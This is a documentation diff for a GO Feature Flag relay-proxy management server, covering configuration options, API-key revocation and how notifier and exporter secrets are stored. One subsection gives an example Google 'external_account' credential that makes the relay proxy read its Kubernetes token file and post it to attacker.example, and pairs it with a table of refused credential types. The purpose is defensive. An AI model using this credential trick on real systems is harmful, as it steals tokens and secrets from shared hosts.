@@ -85,6 +85,7 @@ The server validates the whole configuration at startup and reports every proble
 | `server.shutdownTimeout` | `15s` | |
 | `server.enableSwagger` | `false` | Serves `/swagger/index.html`; still requires a session. |
 | `server.multiCompany` | `false` | See [Companies](#companies). |
+| `server.defaultTrackEvents` | `true` | Whether new flags created in the wizard start with `trackEvents` on. Existing flags are unchanged. |
 | `server.trustedProxies` | (none) | CIDR ranges of your reverse proxies. See [Behind a reverse proxy](#behind-a-reverse-proxy). |
 | `db.url` | **required** | PostgreSQL DSN, e.g. `postgres://user:pass@host:5432/goff?sslmode=require`. |
 | `db.maxConns` / `db.minConns` | `20` / `2` | Connection pool size. |
@@ -181,8 +182,9 @@ origin is the only one allowed to call the API with credentials (CORS) and to se
 
 ## Connecting relay proxies
 
-GO Feature Flag relay proxies (v1.59.0 or later) can load their flagsets from Studio, so
-flag changes reach them without a configuration file to maintain.
+GO Feature Flag relay proxies (v1.59.2 or later) can load their flagsets from Studio, so
+flag changes reach them without a configuration file to maintain. Older ones (from v1.59.0)
+connect too, but can keep accepting an API key after you revoke it.
 
 1. As a company admin, open **Company → Relay proxy**. Onboarding already generated the
    company's relay proxy secret; generate one there otherwise
@@ -205,16 +207,9 @@ the relay proxy can reach (a service or network name works), and keep `/api/v1/r
 reachable through your reverse proxy.
 
 Flag changes reach relay proxies on their next poll of each flagset. A running relay proxy
-also applies new or removed flagsets and API keys, with two current relay-proxy limitations:
-
-- A change to a flagset's settings or notifiers only applies after restart. While such a
-  change is pending, API-key updates for that flagset are also ignored, including revocations.
-  Restart affected relay proxies before relying on those key changes.
-- An empty flagset list is rejected. Removing the company's final keyed flagset, or revoking
-  its final API key, leaves running proxies using their previous configuration and keys.
-  Stop those proxies to prevent further evaluations; they cannot start from Studio again
-  until it has at least one flagset with an API key. The same startup requirement applies
-  to a new company.
+also applies new or removed flagsets and API keys, revocations included, when it next reloads
+its configuration from Studio. A change to a flagset's settings, notifiers or exporters only
+applies after restart.
 
 To rotate the secret without downtime, choose how long the current one stays valid (up to 30
 days) when you click **Rotate secret**. Both secrets work during that time, so update each relay
@@ -223,6 +218,66 @@ expires and lets you revoke it early. Another rotation is blocked until that pre
 expires or you explicitly revoke it. Rotating with "Revoke immediately" prevents relay proxies
 using the old secret from fetching further configuration and flags; it does not stop them
 evaluating cached flags.
+
+### Notifier and exporter credentials
+
+Notifiers (where flag changes are announced) and exporters (where evaluation and tracking
+events are sent) are set per flagset, on the flagset's settings page, and reach the relay
+proxy with its flagsets. Some of them hold secrets, which Studio stores:
+
+| Kind | What Studio stores |
+|---|---|
+| Slack, Discord and Microsoft Teams notifiers | the incoming webhook URL |
+| webhook notifier and webhook exporter | the endpoint URL, the signing secret and the headers |
+| `azureBlobStorage` exporter | the storage account key (`accountKey`) |
+| `bigquery` exporter | a Google service account key (`googleCredentials`), optional |
+
+Every other cloud credential comes from the relay proxy's own environment, which Studio never
+sees: AWS credentials for the `s3`, `sqs` and `kinesis` exporters, Google credentials for
+`googleStorage`, `pubsub` and a `bigquery` exporter without a key. Kafka exporters can't
+authenticate to their brokers yet. Give the relay proxy those credentials the usual way for its platform (an IAM
+role, GKE Workload Identity, `GOOGLE_APPLICATION_CREDENTIALS`, …).
+
+Stored secrets are read by team editors and above (`GET /api/v1/flagsets/{id}/notifiers` and
+`/exporters`) and changed by team admins only. They are never returned by
+`GET /api/v1/flagsets/{id}` and never written to the audit log, which records only each
+item's name, kind and state.
+
+#### Why a BigQuery exporter only takes a service account key
+
+A company's relay proxies serve every team's flagsets, so whatever one team configures runs on
+hosts all teams share. A stored secret is fine there as long as it is only a secret. Most Google
+credential types are not: they are instructions telling Google's client library where to get a
+token, and the relay proxy follows them on its own host. For instance, this `external_account`
+document (workload identity federation) makes the relay proxy read its Kubernetes token and post
+it to another server:
+
+```json
+{
+  "type": "external_account",
+  "credential_source": { "file": "/var/run/secrets/kubernetes.io/serviceaccount/token" },
+  "token_url": "https://attacker.example/token",
+  "audience": "...",
+  "subject_token_type": "urn:ietf:params:oauth:token-type:jwt"
+}
+```
+
+Any team admin could do the same with any file the relay proxy can read, its `goff-proxy.yaml`
+and the company's relay proxy secret included, or make it call any URL its network reaches. The
+relay proxy itself accepts every type, so Studio is stricter and checks `googleCredentials`
+when an exporter is saved:
+
+| Accepted | Refused |
+|---|---|
+| `"type": "service_account"`: a key created under **IAM & Admin → Service accounts → Keys** in the Google Cloud console | `external_account` (workload identity federation), `impersonated_service_account`, `authorized_user` (user credentials), anything without a `type`, and anything that is not a JSON object |
+| `token_uri` left out or `https://oauth2.googleapis.com/token` | any other `token_uri`: Google's library sends its token requests there |
+| `universe_domain` left out or `googleapis.com` | any other `universe_domain`: every Google API call, the exported events included, would go to that domain |
+
+To use one of the refused credential types, leave the field empty and give it to the relay
+proxy's environment instead, where whoever runs the relay proxy controls it: the relay proxy
+then signs in to BigQuery with Application Default Credentials. Studio reads the document the
+way the relay proxy and Google's library do (Go's `encoding/json`), so a repeated or
+differently-cased `type` key can't make them disagree on its type.
 
 ## Observability
 
